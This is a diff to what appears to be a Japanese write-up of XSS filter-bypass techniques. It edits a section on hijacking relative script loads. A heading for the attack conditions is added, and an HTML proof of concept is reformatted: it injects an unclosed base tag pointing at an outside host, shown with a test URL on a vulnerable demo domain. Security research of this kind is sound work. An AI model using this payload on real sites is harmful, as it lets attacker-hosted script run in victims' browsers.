@@ -242,6 +242,7 @@ PoC:
 ```
 
 #### 相対URLでロードしているスクリプトの利用
+攻撃可能条件:
 1. 任意のタグが書けるXSSがある
 2. 直後に空白文字がこないか、それ以降に`'"`がある
 3. それ以降に相対URLでスクリプトをロードしている部分がある
@@ -250,8 +251,7 @@ PoC:
 
 https://vulnerabledoma.in/bypass/text?type=9&q=%3Cbase%20href=//cors.l0.cm/
 ```html
-<div><base href=//cors.l0.cm/</div>
-<script src=/test.js></script>
+<div><base href=//cors.l0.cm/</div><script src=/test.js></script>
 ```
 
 ### ISO-2022-JPのエスケープシーケンスの利用
